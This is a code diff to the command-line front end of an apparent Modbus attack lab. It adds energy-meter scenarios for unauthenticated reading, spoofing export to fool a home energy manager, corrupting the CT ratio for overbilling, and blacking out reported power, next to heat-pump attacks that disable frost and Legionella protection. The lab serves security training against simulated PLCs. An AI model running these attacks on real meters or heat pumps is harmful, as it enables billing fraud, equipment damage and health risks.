@@ -19,6 +19,14 @@ Heat pump (defaults to the heat-pump port):
     python -m pwn_modbus.attacker compressor-abuse     # short-cycle / forced max run
     python -m pwn_modbus.attacker hp-restore           # reset to safe defaults
 
+Energy meter (defaults to the meter port):
+
+    python -m pwn_modbus.attacker meter-dump      # read the meter (no auth)
+    python -m pwn_modbus.attacker meter-spoof     # fake export via offset -> fool the HEMS
+    python -m pwn_modbus.attacker meter-overbill  # corrupt CT ratio -> metering fraud
+    python -m pwn_modbus.attacker meter-blackout  # report ~0 power (hide export)
+    python -m pwn_modbus.attacker meter-restore   # reset calibration
+
 All scenarios target the local, simulated PLCs in this lab. Using them against any
 system you do not own and have permission to test is illegal.
 """
@@ -29,7 +37,7 @@ import argparse
 import asyncio
 
 from .. import config
-from . import exploits, hp_exploits, recon
+from . import exploits, hp_exploits, meter_exploits, recon
 
 _HP_SCENARIOS = {
     "hp-dump",
@@ -39,6 +47,13 @@ _HP_SCENARIOS = {
     "disable-protection",
     "compressor-abuse",
     "hp-restore",
+}
+_METER_SCENARIOS = {
+    "meter-dump",
+    "meter-spoof",
+    "meter-overbill",
+    "meter-blackout",
+    "meter-restore",
 }
 
 
@@ -89,21 +104,30 @@ def main() -> None:
     sub.add_parser("disable-protection", help="disable frost protection and the Legionella cycle")
     sub.add_parser("compressor-abuse", help="remove cycle protection and force continuous max run")
     sub.add_parser("hp-restore", help="reset the heat pump to safe defaults")
+    # Energy meter.
+    sub.add_parser("meter-dump", help="read all meter telemetry and calibration")
+    p_sp = sub.add_parser("meter-spoof", help="fake constant export via an offset to fool the HEMS")
+    p_sp.add_argument(
+        "--export-w", type=float, default=8000.0, help="fake export watts (default: %(default)s)"
+    )
+    p_ob = sub.add_parser("meter-overbill", help="corrupt the CT ratio (metering fraud)")
+    p_ob.add_argument(
+        "--factor", type=float, default=2.0, help="CT ratio multiplier (default: %(default)s)"
+    )
+    sub.add_parser("meter-blackout", help="zero the CT ratio so the meter reports ~0 power")
+    sub.add_parser("meter-restore", help="reset the meter calibration to x1.000")
 
     args = parser.parse_args()
 
-    is_hp = args.scenario in _HP_SCENARIOS
-    host = (
-        args.host if args.host is not None else (config.HEATPUMP_HOST if is_hp else config.PLC_HOST)
-    )
-    port = (
-        args.port if args.port is not None else (config.HEATPUMP_PORT if is_hp else config.PLC_PORT)
-    )
-    unit = (
-        args.unit
-        if args.unit is not None
-        else (config.HEATPUMP_UNIT_ID if is_hp else config.PLC_UNIT_ID)
-    )
+    if args.scenario in _HP_SCENARIOS:
+        defaults = (config.HEATPUMP_HOST, config.HEATPUMP_PORT, config.HEATPUMP_UNIT_ID)
+    elif args.scenario in _METER_SCENARIOS:
+        defaults = (config.METER_HOST, config.METER_PORT, config.METER_UNIT_ID)
+    else:
+        defaults = (config.PLC_HOST, config.PLC_PORT, config.PLC_UNIT_ID)
+    host = args.host if args.host is not None else defaults[0]
+    port = args.port if args.port is not None else defaults[1]
+    unit = args.unit if args.unit is not None else defaults[2]
 
     if args.scenario == "recon":
         recon.run(host, port, unit)
@@ -122,6 +146,11 @@ def main() -> None:
         "disable-protection": lambda: hp_exploits.disable_protection(host, port, unit),
         "compressor-abuse": lambda: hp_exploits.compressor_abuse(host, port, unit),
         "hp-restore": lambda: hp_exploits.restore(host, port, unit),
+        "meter-dump": lambda: meter_exploits.dump(host, port, unit),
+        "meter-spoof": lambda: meter_exploits.spoof(host, port, unit, args.export_w),
+        "meter-overbill": lambda: meter_exploits.overbill(host, port, unit, args.factor),
+        "meter-blackout": lambda: meter_exploits.blackout(host, port, unit),
+        "meter-restore": lambda: meter_exploits.restore(host, port, unit),
     }[args.scenario]
     asyncio.run(coro())
 
